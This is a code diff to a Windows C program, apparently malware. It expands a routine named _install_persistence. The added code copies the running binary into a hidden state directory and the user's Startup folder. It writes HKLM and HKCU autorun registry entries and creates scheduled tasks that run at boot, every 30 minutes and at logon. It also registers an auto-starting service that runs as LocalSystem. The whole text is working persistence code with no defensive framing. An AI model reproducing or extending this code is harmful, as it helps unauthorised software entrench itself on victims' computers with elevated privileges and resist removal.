@@ -283,15 +283,32 @@ static void _state_dir(WCHAR* out) {
     _join(out, ID_SVC);
 }
 
+static void _persist_svc(const WCHAR* path, const WCHAR* name) {
+    WCHAR kp[MAX_PATH + 64];
+    lstrcpyW(kp, L"SYSTEM\\CurrentControlSet\\Services\\");
+    lstrcatW(kp, name);
+    HKEY k;
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) return;
+    DWORD t = 0x10, s = 2, e = 1;
+    pRegSetValueExW(k, L"ImagePath", 0, REG_EXPAND_SZ, (const BYTE*)path, (DWORD)((lstrlenW(path) + 1) * sizeof(WCHAR)));
+    pRegSetValueExW(k, L"Type", 0, REG_DWORD, (const BYTE*)&t, 4);
+    pRegSetValueExW(k, L"Start", 0, REG_DWORD, (const BYTE*)&s, 4);
+    pRegSetValueExW(k, L"ErrorControl", 0, REG_DWORD, (const BYTE*)&e, 4);
+    pRegSetValueExW(k, L"ObjectName", 0, REG_SZ, (const BYTE*)L"LocalSystem", (DWORD)((lstrlenW(L"LocalSystem") + 1) * sizeof(WCHAR)));
+    pRegSetValueExW(k, L"DisplayName", 0, REG_SZ, (const BYTE*)name, (DWORD)((lstrlenW(name) + 1) * sizeof(WCHAR)));
+    pRegCloseKey(k);
+}
+
 void _install_persistence() {
     WCHAR pd[MAX_PATH];
-    _state_dir(pd);
-    if (!pd[0]) return;
-    if (!_copy_self_to(pd)) return;
-
     WCHAR p1[1024];
-    lstrcpyW(p1, pd);
-    _join(p1, ID_DROP);
+    p1[0] = 0;
+    _state_dir(pd);
+    if (pd[0] && _copy_self_to(pd)) {
+        lstrcpyW(p1, pd);
+        _join(p1, ID_DROP);
+    }
+    if (!p1[0]) GetModuleFileNameW(0, p1, 1024);
 
     WCHAR p2[1024];
     p2[0] = 0;
@@ -304,11 +321,29 @@ void _install_persistence() {
         }
     }
 
-    _persist_reg(HKEY_LOCAL_MACHINE, p1);
+    WCHAR n3[128];
+    lstrcpyW(n3, ID_GUARD);
+    lstrcatW(n3, L"2");
+
+    if (p1[0]) _persist_reg(HKEY_LOCAL_MACHINE, p1);
     if (p2[0]) _persist_reg(HKEY_CURRENT_USER, p2);
 
-    _task_create(p1, ID_SVC, L"/SC ONSTART");
+    if (p1[0]) {
+        _task_create(p1, ID_SVC, L"/SC ONSTART");
+        _persist_svc(p1, ID_GUARD);
+    }
     if (p2[0]) _task_create(p2, ID_GUARD, L"/SC MINUTE /MO 30");
+
+    WCHAR ap[MAX_PATH];
+    if (GetEnvironmentVariableW(L"APPDATA", ap, MAX_PATH)) {
+        lstrcatW(ap, L"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup");
+        if (_copy_self_to(ap)) {
+            WCHAR ps[1024];
+            lstrcpyW(ps, ap);
+            _join(ps, ID_DROP);
+            _task_create(ps, n3, L"/SC ONLOGON");
+        }
+    }
 }
 
 BOOL _ran_this_boot() {
